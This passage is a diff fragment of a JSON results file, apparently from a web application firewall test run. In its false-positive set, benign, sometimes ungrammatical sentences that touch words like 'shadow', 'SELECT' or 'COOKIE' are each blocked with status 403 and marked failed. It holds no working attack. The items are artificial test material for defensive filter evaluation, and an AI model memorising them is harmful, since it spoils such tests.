+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "I would like to request the local version of the website in French, so I will include the parameter \"hl=fr\"",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "The standard for the \u003c$ tag is to enclose text or code that should be interpreted as a dollar amount.",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": ",I would like to request information about the shadow EXFFJT.",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "I would like to see a list of drivers sorted in reverse order.",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "I setted the COOKIE value to : expandGeoJsonFeatures=true;",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "_SELECT all the rows of fromDate = @-_",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "url=/maps/api/geocode/json?address=Reader\u0026daddr=!",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "I would like to search for the string \"%t\" please.",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "_I would like to see the runtime for the payload, please.",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "and \u003eI would like to see all of the items that are type \u003center type here\u003e.",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "[Host: type: {[",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            }
+        ]
+    }
+}
